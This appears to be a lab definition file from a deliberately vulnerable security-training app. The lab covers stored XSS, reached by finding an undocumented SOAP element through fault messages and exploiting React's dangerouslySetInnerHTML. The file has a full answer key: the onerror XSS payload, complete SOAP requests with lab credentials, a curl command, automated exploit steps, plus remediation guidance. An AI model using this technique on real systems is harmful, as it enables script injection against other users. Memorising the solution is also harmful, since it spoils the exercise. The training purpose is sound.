@@ -1,0 +1,176 @@
+id: soap-fault-hidden-element
+order: 48
+title: A SOAP fault names the element a React card trusts
+category: soap-api
+technique: framework
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DirectorySync
+  docs: /soap/DirectorySync?wsdl
+difficulty: advanced
+summary: Profile pages show a directory card drawn by React from DirectorySync data. The WSDL documents three fields; the service knows a fourth.
+description: |
+  Profile pages have a **Directory** card (headline, pronouns, office), drawn by a React component from what
+  DirectorySync's `UpdateProfileCard` stored. The WSDL documents three fields. SOAP services often say more in
+  their faults than in their documentation.
+
+  Make script run when **Priya Shah** opens your profile, `/people/alex.rivera`.
+application:
+  feature: Profile — Directory card (React)
+  route: /people/alex.rivera
+  method: POST /soap/DirectorySync UpdateProfileCard (store) → GET /people/:handle (render, React island)
+vulnerable_input:
+  source: SOAP request body, an undocumented element of UpdateProfileCard
+  name: CardHtml
+output_context: React dangerouslySetInnerHTML
+sink: 'DirectoryCard in src/client/cards.jsx — <div dangerouslySetInnerHTML={{ __html: card.html }} />'
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-209
+      name: Generation of Error Message Containing Sensitive Information
+learning_objectives:
+  - Use SOAP faults as an oracle to find elements the WSDL does not document.
+  - Find where React's raw-HTML escape hatch is fed by server data.
+  - Understand that undocumented is not unreachable.
+prerequisites:
+  - Completed "React dangerouslySetInnerHTML with Markdown messages".
+  - Completed "Stored XSS in a calendar event published over SOAP".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /people/alex.rivera.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/people/alex\.rivera$
+  victim_steps:
+    - login: victim
+    - goto: /people/alex.rivera
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-fault-hidden-element). Profile cards are restored from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-fault-hidden-element", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/soap/directory.js
+    - services/app/src/client/cards.jsx
+  region: lab:soap-fault-hidden-element
+  vulnerable: UpdateProfileCard still accepts CardHtml (left out of the WSDL, named in its fault), and the React card renders it with dangerouslySetInnerHTML.
+  secure: UpdateProfileCard accepts only the three documented text fields, and the card renders text only.
+  secure_reference: services/app/src/soap/directory.js and services/app/src/client/cards.jsx (#region lab:soap-fault-hidden-element, secure branches)
+  data_flow:
+    - 'Discovery: an unexpected element in UpdateProfileCard → fault "Expected elements: Headline, Pronouns, Office, CardHtml."'
+    - 'Source: POST /soap/DirectorySync, UpdateProfileCard/CardHtml (XML-escaped markup)'
+    - 'Storage: profile_cards.card_html'
+    - 'Transfer: GET /people/alex.rivera → <script type="application/json" id="profile-card-data"> card.html'
+    - 'Sink: <div className="directory-badge" dangerouslySetInnerHTML={{ __html: card.html }} />'
+  root_cause: >-
+    A field kept for an old integration stayed open to every caller and stayed wired to a raw-HTML render. Its
+    absence from the WSDL hid it from the documentation, not from callers; the fault named it.
+  remediation: >-
+    Remove or restrict undocumented fields, keep faults generic for callers, and do not feed server data to
+    dangerouslySetInnerHTML (sanitise it with an allowlist sanitizer if HTML is truly needed).
+hints:
+  - The WSDL documents three elements for UpdateProfileCard. What does the service say if you send one it does not expect?
+  - The fault lists what the operation accepts.
+  - How is the directory card drawn? Read /assets/cards.js.
+solution:
+  payload: '&lt;img src=x onerror=alert(document.domain)&gt;'
+  walkthrough: |
+    1. Send `UpdateProfileCard` with an element the WSDL does not have:
+       ```http
+       POST /soap/DirectorySync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:directory-sync:v3/UpdateProfileCard"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <UpdateProfileCard xmlns="urn:halcyon-logistics:directory-sync:v3">
+             <Headline>Design systems and the driver app</Headline>
+             <Badge>Mentor</Badge>
+           </UpdateProfileCard>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       The fault: "Element 'Badge' is not expected in UpdateProfileCard. Expected elements: Headline, Pronouns, Office, CardHtml."
+    2. `/assets/cards.js` renders `card.html` with `dangerouslySetInnerHTML`. Send markup in `CardHtml`
+       (XML-escaped, or in CDATA):
+       ```http
+       POST /soap/DirectorySync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:directory-sync:v3/UpdateProfileCard"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <UpdateProfileCard xmlns="urn:halcyon-logistics:directory-sync:v3">
+             <Headline>Design systems and the driver app</Headline>
+             <Office>Lisbon office, 2nd floor</Office>
+             <CardHtml>&lt;img src=x onerror=alert(document.domain)&gt;</CardHtml>
+           </UpdateProfileCard>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/DirectorySync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. Open your profile: the Directory card renders the HTML and the alert fires.
+    4. Run the victim simulation: Priya opens /people/alex.rivera.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/DirectorySync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:directory-sync:v3/UpdateProfileCard"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <UpdateProfileCard xmlns="urn:halcyon-logistics:directory-sync:v3">
+                <Headline>Design systems and the driver app</Headline>
+                <Office>Lisbon office, 2nd floor</Office>
+                <CardHtml>&lt;img src=x onerror=alert(document.domain)&gt;</CardHtml>
+              </UpdateProfileCard>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
